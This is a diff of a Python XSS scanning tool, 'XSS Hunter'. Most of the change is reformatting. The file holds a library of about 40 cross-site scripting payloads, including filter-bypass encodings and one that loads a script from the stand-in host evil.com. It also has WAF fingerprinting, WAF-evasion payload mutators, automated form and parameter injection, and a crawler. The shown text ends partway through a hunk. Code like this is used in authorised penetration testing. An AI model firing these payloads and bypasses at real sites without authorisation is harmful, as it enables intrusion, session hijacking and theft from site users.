@@ -11,42 +11,41 @@ Usage:
     python xss_hunter.py -u "https://target.com/page" --json results.json
 """
 
-import sys
-import os
-import re
-import json
-import time
-import random
-import string
 import argparse
+import html
+import json
+import random
+import re
+import string
+import sys
+import time
+import urllib.error
 import urllib.parse
 import urllib.request
-import urllib.error
-import http.cookiejar
-import html
-import hashlib
 from datetime import datetime
-from collections import defaultdict
 
 # ─────────────────────────────────────────────
 #  ANSI COLOR CODES
 # ─────────────────────────────────────────────
 
+
 class Color:
-    RESET   = "\033[0m"
-    BOLD    = "\033[1m"
-    RED     = "\033[91m"
-    GREEN   = "\033[92m"
-    YELLOW  = "\033[93m"
-    BLUE    = "\033[94m"
+    RESET = "\033[0m"
+    BOLD = "\033[1m"
+    RED = "\033[91m"
+    GREEN = "\033[92m"
+    YELLOW = "\033[93m"
+    BLUE = "\033[94m"
     MAGENTA = "\033[95m"
-    CYAN    = "\033[96m"
-    WHITE   = "\033[97m"
-    GREY    = "\033[90m"
+    CYAN = "\033[96m"
+    WHITE = "\033[97m"
+    GREY = "\033[90m"
+
 
 def cprint(msg, color=Color.WHITE, bold=False):
     prefix = Color.BOLD if bold else ""
     print(f"{prefix}{color}{msg}{Color.RESET}")
+
 
 def banner():
     art = r"""
@@ -59,8 +58,12 @@ def banner():
 """
     cprint(art, Color.RED, bold=True)
     cprint("  XSS Hunter v1.0 — by G4MEOVER18 (Yanis)", Color.CYAN, bold=True)
-    cprint("  Inspired by XSStrike (s0md3v) — https://github.com/s0md3v/XSStrike", Color.GREY)
+    cprint(
+        "  Inspired by XSStrike (s0md3v) — https://github.com/s0md3v/XSStrike",
+        Color.GREY,
+    )
     cprint("  For authorized security testing only!\n", Color.YELLOW)
+
 
 # ─────────────────────────────────────────────
 #  PAYLOAD LIBRARY  (30+ payloads, tagged by context)
@@ -68,58 +71,141 @@ def banner():
 
 PAYLOADS = [
     # ── HTML context ──────────────────────────────────────────────────────────
-    {"payload": "<script>alert(1)</script>",                              "context": "html",      "severity": "HIGH"},
-    {"payload": "<script>alert('XSS')</script>",                         "context": "html",      "severity": "HIGH"},
-    {"payload": "<script src=//evil.com/x.js></script>",                 "context": "html",      "severity": "HIGH"},
-    {"payload": "<img src=x onerror=alert(1)>",                          "context": "html",      "severity": "HIGH"},
-    {"payload": "<img src=x onerror=alert`1`>",                          "context": "html",      "severity": "HIGH"},
-    {"payload": "<svg onload=alert(1)>",                                  "context": "svg",       "severity": "HIGH"},
-    {"payload": "<svg/onload=alert(1)>",                                  "context": "svg",       "severity": "HIGH"},
-    {"payload": "<svg><script>alert(1)</script></svg>",                   "context": "svg",       "severity": "HIGH"},
-    {"payload": "<body onload=alert(1)>",                                 "context": "html",      "severity": "HIGH"},
-    {"payload": "<details open ontoggle=alert(1)>",                      "context": "html",      "severity": "HIGH"},
-
+    {"payload": "<script>alert(1)</script>", "context": "html", "severity": "HIGH"},
+    {"payload": "<script>alert('XSS')</script>", "context": "html", "severity": "HIGH"},
+    {
+        "payload": "<script src=//evil.com/x.js></script>",
+        "context": "html",
+        "severity": "HIGH",
+    },
+    {"payload": "<img src=x onerror=alert(1)>", "context": "html", "severity": "HIGH"},
+    {"payload": "<img src=x onerror=alert`1`>", "context": "html", "severity": "HIGH"},
+    {"payload": "<svg onload=alert(1)>", "context": "svg", "severity": "HIGH"},
+    {"payload": "<svg/onload=alert(1)>", "context": "svg", "severity": "HIGH"},
+    {
+        "payload": "<svg><script>alert(1)</script></svg>",
+        "context": "svg",
+        "severity": "HIGH",
+    },
+    {"payload": "<body onload=alert(1)>", "context": "html", "severity": "HIGH"},
+    {
+        "payload": "<details open ontoggle=alert(1)>",
+        "context": "html",
+        "severity": "HIGH",
+    },
     # ── Attribute context ─────────────────────────────────────────────────────
-    {"payload": "\" onmouseover=\"alert(1)",                             "context": "attribute", "severity": "HIGH"},
-    {"payload": "' onmouseover='alert(1)",                               "context": "attribute", "severity": "HIGH"},
-    {"payload": "\" autofocus onfocus=\"alert(1)",                       "context": "attribute", "severity": "HIGH"},
-    {"payload": "' autofocus onfocus='alert(1)",                         "context": "attribute", "severity": "HIGH"},
-    {"payload": "\"><img src=x onerror=alert(1)>",                       "context": "attribute", "severity": "HIGH"},
-    {"payload": "'><img src=x onerror=alert(1)>",                        "context": "attribute", "severity": "HIGH"},
-    {"payload": "\"><svg onload=alert(1)>",                              "context": "attribute", "severity": "HIGH"},
-
+    {"payload": '" onmouseover="alert(1)', "context": "attribute", "severity": "HIGH"},
+    {"payload": "' onmouseover='alert(1)", "context": "attribute", "severity": "HIGH"},
+    {
+        "payload": '" autofocus onfocus="alert(1)',
+        "context": "attribute",
+        "severity": "HIGH",
+    },
+    {
+        "payload": "' autofocus onfocus='alert(1)",
+        "context": "attribute",
+        "severity": "HIGH",
+    },
+    {
+        "payload": '"><img src=x onerror=alert(1)>',
+        "context": "attribute",
+        "severity": "HIGH",
+    },
+    {
+        "payload": "'><img src=x onerror=alert(1)>",
+        "context": "attribute",
+        "severity": "HIGH",
+    },
+    {"payload": '"><svg onload=alert(1)>', "context": "attribute", "severity": "HIGH"},
     # ── Script context (already inside <script>) ───────────────────────────────
-    {"payload": "';alert(1)//",                                          "context": "script",    "severity": "HIGH"},
-    {"payload": "\";alert(1)//",                                         "context": "script",    "severity": "HIGH"},
-    {"payload": "\\';alert(1)//",                                        "context": "script",    "severity": "HIGH"},
-    {"payload": "</script><script>alert(1)</script>",                    "context": "script",    "severity": "HIGH"},
-
+    {"payload": "';alert(1)//", "context": "script", "severity": "HIGH"},
+    {"payload": '";alert(1)//', "context": "script", "severity": "HIGH"},
+    {"payload": "\\';alert(1)//", "context": "script", "severity": "HIGH"},
+    {
+        "payload": "</script><script>alert(1)</script>",
+        "context": "script",
+        "severity": "HIGH",
+    },
     # ── Event handler context ─────────────────────────────────────────────────
-    {"payload": "<input type=text value=x onblur=alert(1) autofocus>",  "context": "event",     "severity": "HIGH"},
-    {"payload": "<select onfocus=alert(1) autofocus>",                   "context": "event",     "severity": "HIGH"},
-    {"payload": "<video src=x onerror=alert(1)>",                        "context": "event",     "severity": "HIGH"},
-    {"payload": "<audio src=x onerror=alert(1)>",                        "context": "event",     "severity": "HIGH"},
-    {"payload": "<iframe onload=alert(1)>",                              "context": "event",     "severity": "HIGH"},
-    {"payload": "<object data=javascript:alert(1)>",                     "context": "event",     "severity": "HIGH"},
-
+    {
+        "payload": "<input type=text value=x onblur=alert(1) autofocus>",
+        "context": "event",
+        "severity": "HIGH",
+    },
+    {
+        "payload": "<select onfocus=alert(1) autofocus>",
+        "context": "event",
+        "severity": "HIGH",
+    },
+    {
+        "payload": "<video src=x onerror=alert(1)>",
+        "context": "event",
+        "severity": "HIGH",
+    },
+    {
+        "payload": "<audio src=x onerror=alert(1)>",
+        "context": "event",
+        "severity": "HIGH",
+    },
+    {"payload": "<iframe onload=alert(1)>", "context": "event", "severity": "HIGH"},
+    {
+        "payload": "<object data=javascript:alert(1)>",
+        "context": "event",
+        "severity": "HIGH",
+    },
     # ── Protocol/URL context ──────────────────────────────────────────────────
-    {"payload": "javascript:alert(1)",                                   "context": "url",       "severity": "HIGH"},
-    {"payload": "JaVaScRiPt:alert(1)",                                   "context": "url",       "severity": "HIGH"},
-    {"payload": "javascript&#58;alert(1)",                               "context": "url",       "severity": "HIGH"},
-    {"payload": "data:text/html,<script>alert(1)</script>",              "context": "url",       "severity": "HIGH"},
-
+    {"payload": "javascript:alert(1)", "context": "url", "severity": "HIGH"},
+    {"payload": "JaVaScRiPt:alert(1)", "context": "url", "severity": "HIGH"},
+    {"payload": "javascript&#58;alert(1)", "context": "url", "severity": "HIGH"},
+    {
+        "payload": "data:text/html,<script>alert(1)</script>",
+        "context": "url",
+        "severity": "HIGH",
+    },
     # ── Filter bypass variants ────────────────────────────────────────────────
-    {"payload": "<ScRiPt>alert(1)</ScRiPt>",                             "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<SCRIPT>alert(1)</SCRIPT>",                             "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<img src=x OnErRoR=alert(1)>",                         "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<%73cript>alert(1)</%73cript>",                         "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<scr<script>ipt>alert(1)</scr</script>ipt>",           "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<svg onload=\"&#97;lert(1)\">",                         "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>", "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<img src=x onerror=\\u0061lert(1)>",                   "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<svg onload=ale\x00rt(1)>",                             "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<img src=x onerror=alert%281%29>",                      "context": "bypass",    "severity": "MEDIUM"},
-    {"payload": "<img src=x onerror=alert%2528%2529>",                   "context": "bypass",    "severity": "MEDIUM"},  # double-encoded
+    {"payload": "<ScRiPt>alert(1)</ScRiPt>", "context": "bypass", "severity": "MEDIUM"},
+    {"payload": "<SCRIPT>alert(1)</SCRIPT>", "context": "bypass", "severity": "MEDIUM"},
+    {
+        "payload": "<img src=x OnErRoR=alert(1)>",
+        "context": "bypass",
+        "severity": "MEDIUM",
+    },
+    {
+        "payload": "<%73cript>alert(1)</%73cript>",
+        "context": "bypass",
+        "severity": "MEDIUM",
+    },
+    {
+        "payload": "<scr<script>ipt>alert(1)</scr</script>ipt>",
+        "context": "bypass",
+        "severity": "MEDIUM",
+    },
+    {
+        "payload": '<svg onload="&#97;lert(1)">',
+        "context": "bypass",
+        "severity": "MEDIUM",
+    },
+    {
+        "payload": "<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>",
+        "context": "bypass",
+        "severity": "MEDIUM",
+    },
+    {
+        "payload": "<img src=x onerror=\\u0061lert(1)>",
+        "context": "bypass",
+        "severity": "MEDIUM",
+    },
+    {"payload": "<svg onload=ale\x00rt(1)>", "context": "bypass", "severity": "MEDIUM"},
+    {
+        "payload": "<img src=x onerror=alert%281%29>",
+        "context": "bypass",
+        "severity": "MEDIUM",
+    },
+    {
+        "payload": "<img src=x onerror=alert%2528%2529>",
+        "context": "bypass",
+        "severity": "MEDIUM",
+    },  # double-encoded
 ]
 
 # ─────────────────────────────────────────────
@@ -139,7 +225,12 @@ WAF_SIGNATURES = {
     },
     "ModSecurity": {
         "headers": ["x-mod-security"],
-        "body": ["mod_security", "modsecurity", "not acceptable!", "406 not acceptable"],
+        "body": [
+            "mod_security",
+            "modsecurity",
+            "not acceptable!",
+            "406 not acceptable",
+        ],
         "status": [403, 406],
     },
     "F5 BIG-IP ASM": {
@@ -195,16 +286,20 @@ DOM_SINKS = [
 #  UTILITY HELPERS
 # ─────────────────────────────────────────────
 
+
 def generate_canary(length=8):
     """Generate a unique canary string to test for reflection."""
     chars = string.ascii_lowercase + string.digits
     return "xssh" + "".join(random.choices(chars, k=length))
 
+
 def encode_double(payload):
     return urllib.parse.quote(urllib.parse.quote(payload))
 
+
 def encode_html_entities(payload):
     return html.escape(payload)
+
 
 def mix_case(payload):
     result = []
@@ -215,9 +310,11 @@ def mix_case(payload):
             result.append(c)
     return "".join(result)
 
+
 def inject_comments(payload):
     """Insert HTML comments into tag names to bypass filters."""
     return payload.replace("<script", "<scr<!---->ipt").replace("<img", "<i<!---->mg")
+
 
 def generate_payload_variants(payload_entry):
     """Generate WAF-bypass variants of a payload."""
@@ -233,6 +330,7 @@ def generate_payload_variants(payload_entry):
 
     return variants
 
+
 def build_url_with_param(url, param, value):
     """Replace or inject a parameter value in a URL."""
     parsed = urllib.parse.urlparse(url)
@@ -241,10 +339,12 @@ def build_url_with_param(url, param, value):
     new_query = urllib.parse.urlencode(params, doseq=True)
     return parsed._replace(query=new_query).geturl()
 
+
 def extract_params(url):
     """Return list of parameter names from URL."""
     parsed = urllib.parse.urlparse(url)
     return list(urllib.parse.parse_qs(parsed.query, keep_blank_values=True).keys())
+
 
 def make_request(url, headers=None, cookies=None, data=None, timeout=10, verbosity=0):
     """Perform HTTP GET or POST; return (response_text, response_headers, status_code)."""
@@ -288,9 +388,11 @@ def make_request(url, headers=None, cookies=None, data=None, timeout=10, verbosi
             cprint(f"    [ERR] Request failed: {ex}", Color.RED)
         return "", {}, 0
 
+
 # ─────────────────────────────────────────────
 #  WAF DETECTION
 # ─────────────────────────────────────────────
+
 
 def detect_waf(url, response_headers, response_body, status_code, verbosity=0):
     """
@@ -331,9 +433,11 @@ def detect_waf(url, response_headers, response_body, status_code, verbosity=0):
 
     return detected
 
+
 # ─────────────────────────────────────────────
 #  REFLECTION TEST
 # ─────────────────────────────────────────────
+
 
 def test_reflection(url, param, canary, cookies=None, verbosity=0):
     """
@@ -349,13 +453,18 @@ def test_reflection(url, param, canary, cookies=None, verbosity=0):
     reflected = canary.lower() in body.lower()
     if verbosity >= 2:
         tag = Color.GREEN + "REFLECTED" if reflected else Color.GREY + "not reflected"
-        cprint(f"    [~] Canary '{canary}' in param '{param}': {tag}{Color.RESET}", Color.RESET)
+        cprint(
+            f"    [~] Canary '{canary}' in param '{param}': {tag}{Color.RESET}",
+            Color.RESET,
+        )
 
     return reflected
+
 
 # ─────────────────────────────────────────────
 #  FORM PARSING
 # ─────────────────────────────────────────────
+
 
 def parse_forms(url, body, verbosity=0):
     """
@@ -364,21 +473,19 @@ def parse_forms(url, body, verbosity=0):
     """
     forms = []
 
-    form_pattern = re.compile(
-        r'<form[^>]*>(.*?)</form>',
-        re.IGNORECASE | re.DOTALL
-    )
+    form_pattern = re.compile(r"<form[^>]*>(.*?)</form>", re.IGNORECASE | re.DOTALL)
     action_pattern = re.compile(r'action=["\']([^"\']*)["\']', re.IGNORECASE)
     method_pattern = re.compile(r'method=["\']([^"\']*)["\']', re.IGNORECASE)
-    input_pattern  = re.compile(
-        r'<input[^>]*>',
-        re.IGNORECASE
+    input_pattern = re.compile(r"<input[^>]*>", re.IGNORECASE)
+    name_pattern = re.compile(r'name=["\']([^"\']*)["\']', re.IGNORECASE)
+    type_pattern = re.compile(r'type=["\']([^"\']*)["\']', re.IGNORECASE)
+    value_pattern = re.compile(r'value=["\']([^"\']*)["\']', re.IGNORECASE)
+    textarea_pattern = re.compile(
+        r'<textarea[^>]*name=["\']([^"\']*)["\'][^>]*>', re.IGNORECASE
     )
-    name_pattern   = re.compile(r'name=["\']([^"\']*)["\']', re.IGNORECASE)
-    type_pattern   = re.compile(r'type=["\']([^"\']*)["\']', re.IGNORECASE)
-    value_pattern  = re.compile(r'value=["\']([^"\']*)["\']', re.IGNORECASE)
-    textarea_pattern = re.compile(r'<textarea[^>]*name=["\']([^"\']*)["\'][^>]*>', re.IGNORECASE)
-    select_pattern   = re.compile(r'<select[^>]*name=["\']([^"\']*)["\'][^>]*>', re.IGNORECASE)
+    select_pattern = re.compile(
+        r'<select[^>]*name=["\']([^"\']*)["\'][^>]*>', re.IGNORECASE
+    )
 
     base_parsed = urllib.parse.urlparse(url)
 
@@ -399,15 +506,17 @@ def parse_forms(url, body, verbosity=0):
         fields = []
         for inp in input_pattern.finditer(form_body):
             inp_html = inp.group(0)
-            name_m  = name_pattern.search(inp_html)
-            type_m  = type_pattern.search(inp_html)
+            name_m = name_pattern.search(inp_html)
+            type_m = type_pattern.search(inp_html)
             value_m = value_pattern.search(inp_html)
             if name_m:
-                fields.append({
-                    "name":  name_m.group(1),
-                    "type":  type_m.group(1).lower() if type_m else "text",
-                    "value": value_m.group(1) if value_m else "",
-                })
+                fields.append(
+                    {
+                        "name": name_m.group(1),
+                        "type": type_m.group(1).lower() if type_m else "text",
+                        "value": value_m.group(1) if value_m else "",
+                    }
+                )
 
         for ta_m in textarea_pattern.finditer(form_body):
             fields.append({"name": ta_m.group(1), "type": "textarea", "value": ""})
@@ -419,13 +528,18 @@ def parse_forms(url, body, verbosity=0):
         forms.append(form_entry)
 
         if verbosity >= 1:
-            cprint(f"  [FORM] Found form: {method} {action} — {len(fields)} field(s)", Color.CYAN)
+            cprint(
+                f"  [FORM] Found form: {method} {action} — {len(fields)} field(s)",
+                Color.CYAN,
+            )
 
     return forms
+
 
 # ─────────────────────────────────────────────
 #  DOM SINK DETECTION
 # ─────────────────────────────────────────────
+
 
 def check_dom_sinks(body, url, verbosity=0):
     """
@@ -433,26 +547,37 @@ def check_dom_sinks(body, url, verbosity=0):
     Returns list of finding dicts.
     """
     findings = []
-    script_blocks = re.findall(r'<script[^>]*>(.*?)</script>', body, re.IGNORECASE | re.DOTALL)
+    script_blocks = re.findall(
+        r"<script[^>]*>(.*?)</script>", body, re.IGNORECASE | re.DOTALL
+    )
     inline_handlers = re.findall(r'on\w+=["\'][^"\']*["\']', body, re.IGNORECASE)
     all_js = "\n".join(script_blocks)
 
     for sink_re in DOM_SINKS:
         matches = re.findall(sink_re, all_js, re.IGNORECASE)
         if matches:
-            sink_name = sink_re.split(r"\s")[0].replace("\\", "").replace("(", "").strip()
-            findings.append({
-                "type":     "DOM_SINK",
-                "url":      url,
-                "sink":     sink_name,
-                "severity": "INFO",
-                "detail":   f"Dangerous JS sink detected: {sink_name}",
-            })
+            sink_name = (
+                sink_re.split(r"\s")[0].replace("\\", "").replace("(", "").strip()
+            )
+            findings.append(
+                {
+                    "type": "DOM_SINK",
+                    "url": url,
+                    "sink": sink_name,
+                    "severity": "INFO",
+                    "detail": f"Dangerous JS sink detected: {sink_name}",
+                }
+            )
             if verbosity >= 1:
                 cprint(f"  [DOM] Dangerous sink found: {sink_name}", Color.MAGENTA)
 
     # Detect use of location.hash / URLSearchParams as source feeding sinks
-    source_patterns = [r"location\.hash", r"location\.search", r"URLSearchParams", r"document\.referrer"]
+    source_patterns = [
+        r"location\.hash",
+        r"location\.search",
+        r"URLSearchParams",
+        r"document\.referrer",
+    ]
     sources_found = []
     for src_re in source_patterns:
         if re.search(src_re, all_js, re.IGNORECASE):
@@ -465,11 +590,20 @@ def check_dom_sinks(body, url, verbosity=0):
 
     return findings
 
+
 # ─────────────────────────────────────────────
 #  URL SCANNER
 # ─────────────────────────────────────────────
 
-def scan_url(url, cookies=None, extra_headers=None, verbosity=0, use_variants=False, findings=None):
+
+def scan_url(
+    url,
+    cookies=None,
+    extra_headers=None,
+    verbosity=0,
+    use_variants=False,
+    findings=None,
+):
     """
     Scan a single URL for reflected XSS in all GET parameters.
     Also parses and tests forms, checks DOM sinks.
@@ -489,25 +623,40 @@ def scan_url(url, cookies=None, extra_headers=None, verbosity=0, use_variants=Fa
         return findings
 
     # ── WAF detection ──────────────────────────────────────────────────────
-    waf_probe_url = build_url_with_param(
-        url,
-        list(urllib.parse.parse_qs(urllib.parse.urlparse(url).query).keys() or ["xssh_probe"]),
-        "<script>alert(1)</script>"
-    ) if extract_params(url) else url
+    waf_probe_url = (
+        build_url_with_param(
+            url,
+            list(
+                urllib.parse.parse_qs(urllib.parse.urlparse(url).query).keys()
+                or ["xssh_probe"]
+            ),
+            "<script>alert(1)</script>",
+        )
+        if extract_params(url)
+        else url
+    )
 
     waf_body, waf_headers, waf_status = make_request(
         waf_probe_url, headers=extra_headers, cookies=cookies, verbosity=verbosity
     )
-    detected_wafs = detect_waf(url, waf_headers or resp_headers, waf_body or body, waf_status or status, verbosity)
+    detected_wafs = detect_waf(
+        url,
+        waf_headers or resp_headers,
+        waf_body or body,
+        waf_status or status,
+        verbosity,
+    )
 
     if detected_wafs:
-        findings.append({
-            "type": "WAF_DETECTED",
-            "url": url,
-            "wafs": detected_wafs,
-            "severity": "INFO",
-            "detail": f"WAF(s) detected: {', '.join(detected_wafs)}",
-        })
+        findings.append(
+            {
+                "type": "WAF_DETECTED",
+                "url": url,
+                "wafs": detected_wafs,
+                "severity": "INFO",
+                "detail": f"WAF(s) detected: {', '.join(detected_wafs)}",
+            }
+        )
 
     # ── DOM sink check ─────────────────────────────────────────────────────
     dom_findings = check_dom_sinks(body, url, verbosity)
@@ -526,21 +675,33 @@ def scan_url(url, cookies=None, extra_headers=None, verbosity=0, use_variants=Fa
             cprint(f"\n  [>] Testing param: {param}", Color.BLUE)
 
         # Reflection test
-        reflected = test_reflection(url, param, canary, cookies=cookies, verbosity=verbosity)
+        reflected = test_reflection(
+            url, param, canary, cookies=cookies, verbosity=verbosity
+        )
         if not reflected:
             if verbosity >= 1:
-                cprint(f"  [-] Param '{param}' not reflected, skipping payloads", Color.GREY)
+                cprint(
+                    f"  [-] Param '{param}' not reflected, skipping payloads",
+                    Color.GREY,
+                )
             continue
 
         cprint(f"  [+] Param '{param}' is REFLECTED — testing payloads...", Color.GREEN)
 
         for p_entry in PAYLOADS:
-            payloads_to_try = generate_payload_variants(p_entry) if use_variants else [p_entry["payload"]]
+            payloads_to_try = (
+                generate_payload_variants(p_entry)
+                if use_variants
+                else [p_entry["payload"]]
+            )
 
             for payload in payloads_to_try:
                 test_url = build_url_with_param(url, param, payload)
                 p_body, p_headers, p_status = make_request(
-                    test_url, headers=extra_headers, cookies=cookies, verbosity=verbosity
+                    test_url,
+                    headers=extra_headers,
+                    cookies=cookies,
+                    verbosity=verbosity,
                 )
 
                 if not p_body:
@@ -549,13 +710,23 @@ def scan_url(url, cookies=None, extra_headers=None, verbosity=0, use_variants=Fa
                 # Check if payload reflected unencoded (= likely executable)
                 # Look for key XSS indicators in response
                 xss_indicators = [
-                    "<script", "onerror=", "onload=", "onfocus=", "onmouseover=",
-                    "javascript:", "alert(", "svg", "iframe",
+                    "<script",
+                    "onerror=",
+                    "onload=",
+                    "onfocus=",
+                    "onmouseover=",
+                    "javascript:",
+                    "alert(",
+                    "svg",
+                    "iframe",
                 ]
                 payload_reflected = False
                 encoded_check = urllib.parse.unquote(payload).lower()
                 for indicator in xss_indicators:
-                    if indicator.lower() in p_body.lower() and encoded_check[:10].lower() in p_body.lower():
+                    if (
+                        indicator.lower() in p_body.lower()
+                        and encoded_check[:10].lower() in p_body.lower()
+                    ):
                         payload_reflected = True
                         break
 
@@ -564,20 +735,23 @@ def scan_url(url, cookies=None, extra_headers=None, verbosity=0, use_variants=Fa
                     color = Color.RED if severity == "HIGH" else Color.YELLOW
                     cprint(
                         f"  [!!!] XSS FOUND [{severity}] param='{param}' context='{p_entry['context']}'",
-                        color, bold=True
+                        color,
+                        bold=True,
                     )
                     cprint(f"        Payload: {payload[:120]}", color)
                     cprint(f"        URL: {test_url[:200]}", Color.GREY)
 
-                    findings.append({
-                        "type":     "XSS_REFLECTED",
-                        "url":      test_url,
-                        "param":    param,
-                        "payload":  payload,
-                        "context":  p_entry["context"],
-                        "severity": severity,
-                        "detail":   f"Reflected XSS via param '{param}', context: {p_entry['context']}",
-                    })
+                    findings.append(
+                        {
+                            "type": "XSS_REFLECTED",
+                            "url": test_url,
+                            "param": param,
+                            "payload": payload,
+                            "context": p_entry["context"],
+                            "severity": severity,
+                            "detail": f"Reflected XSS via param '{param}', context: {p_entry['context']}",
+                        }
+                    )
                     break  # one confirmed hit per payload entry is enough
 
                 time.sleep(0.05)  # polite delay
@@ -585,22 +759,46 @@ def scan_url(url, cookies=None, extra_headers=None, verbosity=0, use_variants=Fa
     # ── Form injection ─────────────────────────────────────────────────────
     forms = parse_forms(url, body, verbosity)
     for form in forms:
-        scan_form(form, url, cookies=cookies, extra_headers=extra_headers,
-                  verbosity=verbosity, use_variants=use_variants, findings=findings)
+        scan_form(
+            form,
+            url,
+            cookies=cookies,
+            extra_headers=extra_headers,
+            verbosity=verbosity,
+            use_variants=use_variants,
+            findings=findings,
+        )
 
     return findings
 
 
-def scan_form(form, base_url, cookies=None, extra_headers=None, verbosity=0, use_variants=False, findings=None):
+def scan_form(
+    form,
+    base_url,
+    cookies=None,
+    extra_headers=None,
+    verbosity=0,
+    use_variants=False,
+    findings=None,
+):
     """Inject XSS payloads into each field of a parsed form."""
     if findings is None:
         findings = []
 
-    action  = form["action"]
-    method  = form["method"]
-    fields  = form["fields"]
+    action = form["action"]
+    method = form["method"]
+    fields = form["fields"]
 
-    testable_types = ("text", "search", "email", "url", "textarea", "hidden", "password", "select")
+    testable_types = (
+        "text",
+        "search",
+        "email",
+        "url",
+        "textarea",
+        "hidden",
+        "password",
+        "select",
+    )
 
     for target_field in fields:
         if target_field["type"] not in testable_types:
@@ -610,15 +808,24 @@ def scan_form(form, base_url, cookies=None, extra_headers=None, verbosity=0, use
         canary = generate_canary()
 
         # Build base form data
-        form_data = {f["name"]: f.get("value", "test") for f in fields if f["name"] != field_name}
+        form_data = {
+            f["name"]: f.get("value", "test") for f in fields if f["name"] != field_name
+        }
         form_data[field_name] = canary
 
         if verbosity >= 1:
-            cprint(f"\n  [FORM] Testing field '{field_name}' in {method} {action}", Color.BLUE)
+            cprint(
+                f"\n  [FORM] Testing field '{field_name}' in {method} {action}",
+                Color.BLUE,
+            )
 
         if method == "POST":
             f_body, f_headers, f_status = make_request(
-                action, headers=extra_headers, cookies=cookies, data=form_data, verbosity=verbosity
+                action,
+                headers=extra_headers,
+                cookies=cookies,
+                data=form_data,
+                verbosity=verbosity,
             )
         else:
             get_url = action + "?" + urllib.parse.urlencode(form_data)
@@ -631,58 +838,86 @@ def scan_form(form, base_url, cookies=None, extra_headers=None, verbosity=0, use
                 cprint(f"  [-] Field '{field_name}' not reflected", Color.GREY)
             continue
 
-        cprint(f"  [+] Form field '{field_name}' is REFLECTED — testing payloads...", Color.GREEN)
+        cprint(
+            f"  [+] Form field '{field_name}' is REFLECTED — testing payloads...",
+            Color.GREEN,
+        )
 
         for p_entry in PAYLOADS[:20]:  # test top 20 for forms to limit requests
-            payloads_to_try = generate_payload_variants(p_entry) if use_variants else [p_entry["payload"]]
+            payloads_to_try = (
+                generate_payload_variants(p_entry)
+                if use_variants
+                else [p_entry["payload"]]
+            )
 
             for payload in payloads_to_try:
                 form_data[field_name] = payload
                 if method == "POST":
                     p_body, _, _ = make_request(
-                        action, headers=extra_headers, cookies=cookies, data=form_data, verbosity=verbosity
+                        action,
+                        headers=extra_headers,
+                        cookies=cookies,
+                        data=form_data,
+                        verbosity=verbosity,
                     )
                 else:
                     get_url = action + "?" + urllib.parse.urlencode(form_data)
                     p_body, _, _ = make_request(
-                        get_url, headers=extra_headers, cookies=cookies, verbosity=verbosity
+                        get_url,
+                        headers=extra_headers,
+                        cookies=cookies,
+                        verbosity=verbosity,
                     )
 
                 if not p_body:
                     continue
 
-                xss_indicators = ["<script", "onerror=", "onload=", "onfocus=", "javascript:", "alert("]
-                payload_reflected = any(ind.lower() in p_body.lower() for ind in xss_indicators) and \
-                                    payload[:8].lower() in p_body.lower()
+                xss_indicators = [
+                    "<script",
+                    "onerror=",
+                    "onload=",
+                    "onfocus=",
+                    "javascript:",
+                    "alert(",
+                ]
+                payload_reflected = (
+                    any(ind.lower() in p_body.lower() for ind in xss_indicators)
+                    and payload[:8].lower() in p_body.lower()
+                )
 
                 if payload_reflected:
                     severity = p_entry["severity"]
                     color = Color.RED if severity == "HIGH" else Color.YELLOW
                     cprint(
                         f"  [!!!] FORM XSS [{severity}] field='{field_name}' context='{p_entry['context']}'",
-                        color, bold=True
+                        color,
+                        bold=True,
                     )
                     cprint(f"        Payload: {payload[:120]}", color)
 
-                    findings.append({
-                        "type":     "XSS_FORM",
-                        "url":      action,
-                        "method":   method,
-                        "field":    field_name,
-                        "payload":  payload,
-                        "context":  p_entry["context"],
-                        "severity": severity,
-                        "detail":   f"Reflected XSS via form field '{field_name}' ({method} {action})",
-                    })
+                    findings.append(
+                        {
+                            "type": "XSS_FORM",
+                            "url": action,
+                            "method": method,
+                            "field": field_name,
+                            "payload": payload,
+                            "context": p_entry["context"],
+                            "severity": severity,
+                            "detail": f"Reflected XSS via form field '{field_name}' ({method} {action})",
+                        }
+                    )
                     break
 
                 time.sleep(0.05)
 
     return findings
 
+
 # ─────────────────────────────────────────────
 #  CRAWLER
 # ─────────────────────────────────────────────
+
 
 def extract_links(base_url, body):
     """Extract same-domain links from HTML body."""
@@ -701,7 +936,7 @@ def extract_links(base_url, body):
 
         # Resolve relative URLs
         full_url = urllib.parse.urljoin(base_url, href)
-        parsed   = urllib.parse.urlparse(full_url)
+        parsed = urllib.parse.urlparse(full_url)
 
         # Same domain only
         if parsed.netloc != base_domain:
@@ -714,13 +949,19 @@ def extract_links(base_url, body):
     return links
 
 
-def crawl_and_scan(start_url, cookies=None, extra_headers=None, verbosity=0,
-                   use_variants=False, max_pages=50):
+def crawl_and_scan(
+    start_url,
+    cookies=None,
+    extra_headers=None,
+    verbosity=0,
+    use_variants=False,
+    max_pages=50,
+):
     """
     Crawl same-domain links starting from start_url, scan each for XSS.
     Returns aggregated findings list.
     """
-    visited  = set()
+    visited = set()
     to_visit = {start_url}
     all_findings = []
     page_count = 0
@@ -737,7 +978,9 @@ def crawl_and_scan(start_url, cookies=None, extra_headers=None, verbosity=0,
         page_count += 1
         cprint(f"\n[CRAWL] Page {page_count}/{max_pages}: {url}", Color.BLUE)
 
-        body, headers, status = make_request(url, headers=extra_headers, cookies=cookies, verbosity=verbosity)
+        body, headers, status = make_request(
+            url, headers=extra_headers, cookies=cookies, verbosity=verbosity
+        )
         if not body:
             continue
 
@@ -749,8 +992,11 @@ def crawl_and_scan(start_url, cookies=None, extra_headers=None, verbosity=0,
 
         # Scan this page
         page_findings = scan_url(
-            url, cookies=cookies, extra_headers=extra_headers,
-            verbosity=verbosity, use_variants=use_variants
+            url,
+            cookies=cookies,
+            extra_headers=extra_headers,
+            verbosity=verbosity,
+            use_variants=use_variants,
         )
         all_findings.extend(page_findings)
 
@@ -759,34 +1005,58 @@ def crawl_and_scan(start_url, cookies=None, extra_headers=None, verbosity=0,
